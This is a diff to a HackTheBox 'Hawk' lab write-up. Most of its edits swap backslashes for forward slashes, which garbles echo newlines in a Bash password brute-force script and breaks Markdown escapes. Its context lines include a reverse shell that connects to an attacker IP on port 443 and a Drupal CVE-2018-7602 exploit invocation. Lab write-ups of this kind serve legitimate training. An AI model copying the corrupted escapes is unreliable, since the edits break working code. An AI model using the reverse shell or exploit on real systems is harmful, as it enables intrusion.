@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Hawk HackTheBox Medium Linux machine writeup covering OpenSSL Cipher Brute
   Force and Decryption, Drupal enumeration/exploitation, and H2 Database
@@ -116,7 +116,7 @@ We use a Bash script to test a password list (e.g. `rockyou.txt`).
 #!/bin/bash
 
 function ctrl_c(){
-    echo -e "\n\n[!] Exiting...\n"
+    echo -e "/n/n[!] Exiting.../n"
     tput cnorm; exit 1
 }
 
@@ -128,7 +128,7 @@ for password in $(cat /usr/share/wordlists/rockyou.txt); do
     openssl aes-256-cbc -d -in drupal.enc -out drupal.decrypted -pass pass:$password &>/dev/null
 
     if [ "$(echo $?)" == "0" ]; then
-        echo -e "\n[+] The password is : $password\n"
+        echo -e "/n[+] The password is : $password/n"
         exit 0
     fi
 done; tput cnorm
@@ -186,7 +186,7 @@ This command allows you to execute the `id` command on the server.
 
 <figure><img src="../../../.gitbook/assets/image (869).png" alt=""><figcaption></figcaption></figure>
 
-**Access to server**\
+**Access to server**/
 To establish access to the server, we need to listen to port 443 with `nc`
 
 ```bash
@@ -200,7 +200,7 @@ Then you create a `index.html` file with the following content to establish a sh
 bash -i >& /dev/tcp/10.10.14.30/443 0>&1
 ```
 
-**Web server and order execution**\
+**Web server and order execution**/
 Launches an HTTP server with Python:
 
 ```bash
@@ -219,7 +219,7 @@ python3 drupa7-CVE-2018-7602.py admin PencilKeyboardScanner123 http://10.10.10.1
 
 <div data-full-width="true"><figure><img src="../../../.gitbook/assets/image (870).png" alt=""><figcaption></figcaption></figure></div>
 
-**Traitement terminal**\
+**Traitement terminal**/
 To manage the terminal, the following commands are used:
 
 ```bash
@@ -322,7 +322,7 @@ This will allow you to access a normal Bash shell from the Python interpreter.
 
 ## Explotation H2 Database
 
-\*\* Analysis of open ports\*\*
+/*/* Analysis of open ports/*/*
 
 To begin with, we list open ports internally using the following command:
 
